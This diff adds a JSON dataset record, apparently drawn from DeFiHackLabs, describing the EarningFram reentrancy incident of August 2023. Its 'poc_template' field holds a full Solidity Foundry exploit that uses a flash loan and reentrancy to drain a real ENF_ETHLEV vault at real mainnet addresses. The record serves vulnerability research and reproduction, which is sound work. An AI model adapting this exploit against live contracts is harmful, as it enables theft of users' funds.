@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230809_earningfram",
+  "slug": "earningfram_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "EarningFram",
+  "attack_date": "2023-08-09",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "EarningFram - Reentrancy - Lost: ~$286k - Lost: ~$286k",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~286K USD$\n// Attacker : https://etherscan.io/address/0xee4b3dd20902fa3539706f25005fa51d3b7bdf1b\n// Attack Contract : https://etherscan.io/address/0xfe141c32e36ba7601d128f0c39dedbe0f6abb983\n// Vulnerable Contract : https://etherscan.io/address/0x863e572b215fd67c855d973f870266cf827aea5e\n// Attack Tx : https://etherscan.io/tx/0x6e6e556a5685980317cb2afdb628ed4a845b3cbd1c98bdaffd0561cb2c4790fa\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x863e572b215fd67c855d973f870266cf827aea5e#code\n\n// @Analysis\n// Twitter Guy : https://twitter.com/Phalcon_xyz/status/1689182459269644288\n\ninterface IENF_ETHLEV is IERC20 {\n    function deposit(uint256 assets, address receiver) external payable returns (uint256);\n\n    function withdraw(uint256 assets, address receiver) external returns (uint256);\n\n    function convertToAssets(\n        uint256 shares\n    ) external view returns (uint256);\n\n    function totalAssets() external view returns (uint256);\n}\n\ncontract ContractTest is Test {\n    IWFTM WETH = IWFTM(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    Uni_Pair_V3 Pair = Uni_Pair_V3(0x88e6A0c2dDD26FEEb64F039a2c41296FcB3f5640);\n    IENF_ETHLEV ENF_ETHLEV = IENF_ETHLEV(0x5655c442227371267c165101048E4838a762675d);\n    address Controller = 0xE8688D014194fd5d7acC3c17477fD6db62aDdeE9;\n    Exploiter exploiter;\n    uint256 nonce;\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 17_875_885);\n        vm.label(address(WETH), \"WETH\");\n        vm.label(address(ENF_ETHLEV), \"ENF_ETHLEV\");\n        vm.label(address(Pair), \"Piar\");\n        exploiter = new Exploiter();\n    }\n\n    function testExploit() external {\n        while (ENF_ETHLEV.totalAssets() > 1 ether) {\n            deal(address(this), 0);\n\n            Pair.flash(address(this), 0, 10_000 ether, abi.encode(10_000 ether));\n\n            emit log_named_decimal_uint(\n                \"Attacker WETH balance after exploit\", WETH.balanceOf(address(this)), WETH.decimals()\n            );\n        }\n    }\n\n    function uniswapV3FlashCallback(uint256 amount0, uint256 amount1, bytes calldata data) external {\n        WETH.withdraw(WETH.balanceOf(address(this)));\n        ENF_ETHLEV.approve(address(ENF_ETHLEV), type(uint256).max);\n        uint256 assets = ENF_ETHLEV.totalAssets();\n        ENF_ETHLEV.deposit{value: assets}(assets, address(this)); // deposit eth, mint shares\n\n        uint256 assetsAmount = ENF_ETHLEV.convertToAssets(ENF_ETHLEV.balanceOf(address(this)));\n        ENF_ETHLEV.withdraw(assetsAmount, address(this)); // withdraw all assets, burn small shares by reentracny, re-enter point\n\n        exploiter.withdraw(); // withdraw all assets\n\n        WETH.deposit{value: address(this).balance}();\n        uint256 amount = abi.decode(data, (uint256));\n        WETH.transfer(address(Pair), amount1 + amount);\n    }\n\n    receive() external payable {\n        if (msg.sender == Controller) {\n            ENF_ETHLEV.transfer(address(exploiter), ENF_ETHLEV.balanceOf(address(this)) - 1);\n            nonce++;\n        }\n    }\n}\n\ncontract Exploiter {\n    IENF_ETHLEV ENF_ETHLEV = IENF_ETHLEV(0x5655c442227371267c165101048E4838a762675d);\n\n    function withdraw() external {\n        ENF_ETHLEV.approve(address(ENF_ETHLEV), type(uint256).max);\n        uint256 assetsAmount = ENF_ETHLEV.convertToAssets(ENF_ETHLEV.balanceOf(address(this)));\n        ENF_ETHLEV.withdraw(assetsAmount, address(this));\n        payable(msg.sender).transfer(address(this).balance);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-08/EarningFram_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$286k"
+  }
+}
